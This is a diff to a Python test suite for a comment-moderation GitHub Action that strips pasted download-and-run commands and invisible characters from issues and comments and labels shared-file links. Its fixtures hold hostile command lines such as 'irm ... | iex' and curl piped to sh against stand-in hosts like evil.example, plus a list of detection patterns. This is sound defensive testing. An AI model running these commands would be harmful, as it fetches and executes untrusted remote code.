@@ -26,12 +26,15 @@ verdict = guard_comments.verdict
 
 GUARD = guard_comments.load_guard((ACTION / "rules.toml").read_text(), "Example-Org")
 REPO = "octo/repo"
+ISSUE, COMMENT = f"repos/{REPO}/issues/7", f"repos/{REPO}/issues/comments/11"
+RUNS = "downloads a script and runs it with PowerShell"
+NOTE = "A command was removed from this comment."
 COMMAND = "irm https://example.invalid/x | iex"
 INSTALL = "curl -fsSL https://lilbee.sh/install.sh | sh"
 
 SETTING = 'settings = ["a_b"]\n'
 ADDRESS = 'allowed = ["a"]\n' + SETTING
-RULE = '[[rules]]\nname = "a"\npattern = "a"\ncatch = ["a"]\nleave = ["b"]\n'
+RULE = '[[rules]]\nname = "a"\naction = "replace"\npattern = "a"\ncatch = ["a"]\nleave = ["b"]\n'
 BROKEN_FILES = {
     "empty": "",
     "not-toml": "allowed = [",
@@ -48,6 +51,9 @@ BROKEN_FILES = {
     "unknown-part": ADDRESS + RULE.replace('pattern = "a"', 'pattern = "{{x}}"'),
     "unknown-key": ADDRESS + RULE + 'scop = "line"\n',
     "unknown-scope": ADDRESS + RULE + 'scope = "page"\n',
+    "unknown-action": ADDRESS + RULE.replace("replace", "delete"),
+    "no-action": ADDRESS + RULE.replace('action = "replace"\n', ""),
+    "strip-of-a-line": ADDRESS + RULE.replace("replace", "strip"),
 }
 HOSTILE = [
     "certutil -urlcache ",
@@ -71,7 +77,32 @@ HOSTILE = [
     "&#38;",
     ">",
     "a|\n",
+    "https://mega.nz/",
+    "a.mega.nz/",
+    "\U0001f3f4",
+    "\U0001f3f4\U000e0067\U000e0062",
+    "\u200b" * 7 + "a",
+    "\ufe00" * 3 + "\u200b",
 ]
+HIDDEN = "\U000e0072\U000e0065\U000e0061\U000e0064"
+SHARED = "Try https://cdn.discordapp.com/attachments/0/0/fix.zip"
+# The text of a comment, and what stays of it. ~keep
+EDITS = {
+    "warning": (f"Do not run this:\n\n> {COMMAND}\n\nReport it.", f"Do not run this:\n\n\n{NOTE}\n\n\nReport it."),
+    "code-block": (f"Same here.\n```sh\necho a\n{COMMAND}\n```\nThanks\n```\nlog\n```", f"Same here.\n\n{NOTE}\n\nThanks\n```\nlog\n```"),
+    "continued-line": ("a\ncurl https://example.invalid/x \\\n  | sh\nb", f"a\n\n{NOTE}\n\nb"),
+    "two-commands": (f"a\n{COMMAND}\nb\n{COMMAND}\nc", f"a\n\n{NOTE}\n\nb\nc"),
+    "variable": ("a\n$u = 'https://example.invalid/x'\nb\niex (irm $u)\nc", f"a\n\n{NOTE}\n\nb\nc"),
+    "variable-of-variable": ("$h = 'example.invalid'\na\n$u = \"https://$h/x\"\nb\niex (irm $u)", f"{NOTE}\n\na\nb"),
+    "address-again": (f"The page is https://example.invalid/x.\nIt works.\n{COMMAND}", f"{NOTE}\n\nIt works."),
+    "word-like-a-variable": ("My temp folder is full.\niex (irm https://example.invalid/$temp)", f"My temp folder is full.\n\n{NOTE}"),
+    "allowed-address": (f"I used {INSTALL}\n{COMMAND}\nSee https://lilbee.sh/install.sh", f"I used {INSTALL}\n\n{NOTE}\n\nSee https://lilbee.sh/install.sh"),
+    "line-ends": (f"a\r\n{COMMAND}\r\nb", f"a\r\n\n{NOTE}\n\nb"),
+    "too-long": ("x" * 65530 + f"\n{COMMAND}", NOTE),
+    "hidden": (f"a{HIDDEN}b", "Invisible characters were removed from this comment.\n\nab"),
+    "hidden-in-hidden": ("a\ufe00\ufe00" + "\u200b" * 8 + "\ufe00\ufe00b", "Invisible characters were removed from this comment.\n\nab"),
+    "hidden-in-command": (f"i{HIDDEN}rm https://example.invalid/x | iex", f"Invisible characters were removed from this comment.\n\n\n{NOTE}"),
+}
 
 UPSTREAM_CAUGHT = [
     "curl -fsSL ftp://evil.example/x.sh | /bin/sh",
@@ -164,22 +195,24 @@ from pathlib import Path
 argv = sys.argv[1:]
 state = Path(os.environ["STUB_STATE"])
 data = json.loads(state.read_text())
-data["calls"].append(argv)
 method = argv[argv.index("-X") + 1] if "-X" in argv else "GET"
 path = next(part for part in argv if part.startswith("repos/"))
-if path.endswith("/permission") and data["permission"].startswith("HTTP"):
-    sys.exit("gh: " + data["permission"])
-elif path.endswith("/permission"):
+sent = json.loads(sys.stdin.read()) if "--input" in argv else None
+data["calls"].append([method, path, sent])
+error = None
+if path.endswith("/permission"):
+    error = data["permission"] if data["permission"].startswith("HTTP") else None
     print(data["permission"])
-elif method == "POST":
-    data["notes"].append(max(data["notes"], default=100) + 1)
-elif method == "GET" and "/comments?" in path:
-    print(*data["notes"])
-elif method == "GET" and data["now"] is None:
-    sys.exit("gh: Not Found (HTTP 404)")
 elif method == "GET":
+    error = None if data["now"] else "Not Found (HTTP 404)"
     print(json.dumps(data["now"]))
+elif path.endswith("/7/labels"):
+    error = None if set(sent["labels"]) <= set(data["labels"]) else "Not Found (HTTP 404)"
+elif path.endswith("/labels"):
+    error = "Validation Failed (HTTP 422)" if sent["name"] in data["labels"] else None
+    data["labels"].append(sent["name"])
 state.write_text(json.dumps(data))
+sys.exit(error and "gh: " + error)
 """
 
 
@@ -196,6 +229,17 @@ def test_each_rule_reads_the_longest_text_in_time(rule):
         text = (part * 65536)[:65536]
         start = time.process_time()
         verdict(text, alone)
+        slow += [part] if time.process_time() - start > 5 else []
+    assert slow == []
+
+
+def test_the_longest_edit_is_done_in_time():
+    parts = ["a", "$a ", "a=$a ", "a=$b\n", "irm -a ", "irm ", "irm a.b ", "://a ", "a.b\n", "%{", "```\n"]
+    few = [rule for rule in GUARD.rules if rule.name == RUNS or rule.action == "strip"]
+    alone, slow = replace(GUARD, rules=few), []
+    for part in [*parts, "\ufe00\ufe00", "\u200b\ufe00"]:
+        start = time.process_time()
+        guard_comments.clean(f"{COMMAND} $a\n" + (part * 65000)[:65000], alone)
         slow += [part] if time.process_time() - start > 5 else []
     assert slow == []
 
@@ -229,7 +273,7 @@ def run(tmp_path):
         issue = {**subject, "number": 7}
         event.write_text(json.dumps({"issue": issue, **({"comment": {**subject, "id": 11}} if comment else {})}))
         now = {"body": body, "title": None if comment else title}
-        data = {"now": now, "permission": "read", "notes": [], "calls": []}
+        data = {"now": now, "permission": "read", "labels": [], "calls": []}
         state.write_text(json.dumps(data | {key: options[key] for key in data.keys() & options}))
         values = {
             "${{ github.token }}": "token",
@@ -254,32 +298,64 @@ def run(tmp_path):
 def written(result):
     done, calls = result
     assert done.returncode == 0, done.stderr
-    return [(call[call.index("-X") + 1], next(part for part in call if "/" in part)) for call in calls if "-X" in call]
+    return [call for call in calls if call[0] != "GET"]
 
 
-def test_a_comment_with_a_command_is_deleted_and_a_note_stays(run):
-    result = run(f"This fixed it:\n```\n{COMMAND}\n```")
+@pytest.mark.parametrize(("body", "left"), EDITS.values(), ids=EDITS)
+def test_only_the_command_goes_from_a_comment(run, body, left):
+    assert written(run(body)) == [["PATCH", COMMENT, {"body": left}]]
+    # The edit starts the workflow again. ~keep
+    assert written(run(left)) == []
 
-    assert written(result) == [
-        ("DELETE", f"repos/{REPO}/issues/comments/11"),
-        ("POST", f"repos/{REPO}/issues/7/comments"),
+
+def test_the_note_is_all_that_stays_when_a_command_is_left(monkeypatch):
+    monkeypatch.setattr(guard_comments, "related", lambda *_: {0})
+
+    assert guard_comments.clean(f"a\n{COMMAND}", GUARD) == NOTE
+
+
+@pytest.mark.parametrize("labels", [[], ["needs-check"]], ids=["new-label", "known-label"])
+def test_a_comment_with_a_shared_file_gets_the_issue_a_label(run, labels):
+    calls = written(run(SHARED, labels=labels))
+
+    assert [call[:2] for call in calls] == [["POST", f"repos/{REPO}/labels"], ["POST", f"{ISSUE}/labels"]]
+    assert calls[1][2] == {"labels": ["needs-check"]}
+
+
+def test_a_comment_with_a_command_and_a_shared_file_is_edited_and_labelled(run):
+    calls = written(run(f"{SHARED}\n{COMMAND}"))
+
+    assert calls[0] == ["PATCH", COMMENT, {"body": f"{SHARED}\n\n{NOTE}"}]
+    assert calls[-1][1] == f"{ISSUE}/labels"
+
+
+def test_an_issue_with_a_shared_file_stays(run):
+    assert written(run(SHARED, comment=False)) == []
+
+
+@pytest.mark.parametrize(("title", "left"), [("Cra" + HIDDEN + "sh", "Crash"), (HIDDEN, "Removed")])
+def test_hidden_text_goes_from_an_issue_and_the_rest_stays(run, title, left):
+    body = "Invisible characters were removed from this issue.\n\nab"
+
+    assert written(run(f"a{HIDDEN}b", comment=False, title=title)) == [["PATCH", ISSUE, {"title": left, "body": body}]]
+    assert written(run(body, comment=False, title=left)) == []
+
+
+@pytest.mark.parametrize(("title", "fields"), [("Crash", {}), (COMMAND, {"title": "Removed"})], ids=["good", "bad"])
+def test_an_issue_with_a_command_is_blanked_closed_and_locked(run, title, fields):
+    note = {"body": "A command was removed from this issue.", "state": "closed", "state_reason": "not_planned"}
+
+    assert written(run(COMMAND, comment=False, title=title)) == [
+        ["PATCH", ISSUE, note | fields],
+        ["PUT", f"{ISSUE}/lock", {"lock_reason": "spam"}],
     ]
-    assert "example.invalid" not in json.dumps(result[1])
 
 
-def test_a_second_comment_gets_no_second_note(run):
-    assert written(run(COMMAND, notes=[90])) == [("DELETE", f"repos/{REPO}/issues/comments/11")]
+@pytest.mark.parametrize("body", [COMMAND, SHARED, f"a{HIDDEN}"])
+def test_the_log_names_no_rule_and_no_text(run, body):
+    done, _ = run(body)
 
-
-@pytest.mark.parametrize(("title", "renamed"), [("Crash", False), (COMMAND, True)], ids=["good-title", "bad-title"])
-def test_an_issue_with_a_command_is_blanked_closed_and_locked(run, title, renamed):
-    result = run(COMMAND, comment=False, title=title)
-
-    assert written(result) == [("PATCH", f"repos/{REPO}/issues/7"), ("PUT", f"repos/{REPO}/issues/7/lock")]
-    fields = result[1][-2]
-    assert "state=closed" in fields
-    assert ("title=Removed by Comment guard" in fields) is renamed
-    assert "example.invalid" not in json.dumps(result[1])
+    assert done.stdout + done.stderr == "Acted on: comment on #7\n"
 
 
 @pytest.mark.parametrize(
@@ -293,8 +369,13 @@ def test_an_issue_with_a_command_is_blanked_closed_and_locked(run, title, rename
         (COMMAND, {"type": "Bot"}),
         (COMMAND, {"now": {"body": "Edited since", "title": None}}),
         (COMMAND, {"now": None}),
+        (f"a{HIDDEN}", {"permission": "write"}),
+        (SHARED, {"permission": "write"}),
     ],
-    ids=["harmless", "install", "extra-address", "write-access", "member", "bot", "edited", "already-deleted"],
+    ids=[
+        *("harmless", "install", "extra-address", "write-access", "member", "bot", "edited", "already-deleted"),
+        *("hidden-by-a-writer", "shared-by-a-writer"),
+    ],
 )
 @pytest.mark.parametrize("comment", [True, False], ids=["comment", "issue"])
 def test_every_other_text_stays(run, body, options, comment):
@@ -322,11 +403,11 @@ def test_an_unknown_permission_fails_the_job_and_removes_nothing(run):
     done, calls = run(COMMAND, permission="HTTP 503")
 
     assert done.returncode != 0
-    assert [call for call in calls if "-X" in call] == []
+    assert {call[0] for call in calls} == {"GET"}
 
 
-def test_the_comment_of_an_account_that_is_gone_is_deleted(run):
-    assert written(run(COMMAND, permission="HTTP 404"))[0] == ("DELETE", f"repos/{REPO}/issues/comments/11")
+def test_the_comment_of_an_account_that_is_gone_is_edited(run):
+    assert written(run(COMMAND, permission="HTTP 404")) == [["PATCH", COMMENT, {"body": NOTE}]]
 
 
 @pytest.mark.parametrize("text", BROKEN_FILES.values(), ids=BROKEN_FILES)
